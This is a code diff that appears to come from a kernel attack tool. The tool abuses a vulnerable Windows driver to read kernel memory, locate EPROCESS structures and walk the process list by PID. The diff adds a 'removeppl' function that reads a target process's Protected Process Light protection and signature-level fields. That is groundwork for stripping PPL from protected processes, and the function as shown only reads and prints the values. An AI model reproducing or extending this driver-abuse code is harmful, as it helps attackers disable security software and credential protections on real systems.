@@ -32,6 +32,7 @@ UINT64 admineprocess(VulnerableDriver& driver, const kerneloffsets& offsets) {
     UINT64 result;
 
     driver.Read(&result, ps_system_pointer, 0x8);
+    printf("Found EPROCESS struct using sedbg at %llx", result);
     return result;
 }
 
@@ -39,6 +40,11 @@ UINT64 admineprocess(VulnerableDriver& driver, const kerneloffsets& offsets) {
 UINT64 getprocessbypid(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets)
 {
     UINT64 listEntry = driver.GetEPROCESS();
+
+    if (listEntry == 0) {
+        printf("Need to run as admin, you do not provide an EPROCESS struct. Finding struct now.\n");
+        listEntry = admineprocess(driver, offsets);
+    }
 
     UINT64 firstEntry = listEntry;
 
@@ -126,3 +132,16 @@ UINT64 getntoskrnlbase(VulnerableDriver& driver, const kerneloffsets& offsets) {
     }
 }
 
+void removeppl(VulnerableDriver& driver, UINT64 pid, const kerneloffsets& offsets) {
+    UINT64 target = getprocessbypid(driver, pid, offsets);
+    
+    UINT64 protection;
+    driver.Read(&protection, target + offsets.EP_PS_PROTECTION, 0x8);
+    UINT64 siglvl;
+    driver.Read(&siglvl, target + offsets.EP_SignatureLevel, 0x8);
+    UINT64 secsiglvl;
+    driver.Read(&secsiglvl, target + offsets.EP_SectionSignatureLevel, 0x8);
+
+    printf("protection: %llx, signature level: %llx, sectionsigleve: %llx \n", protection, siglvl, secsiglvl);
+
+}
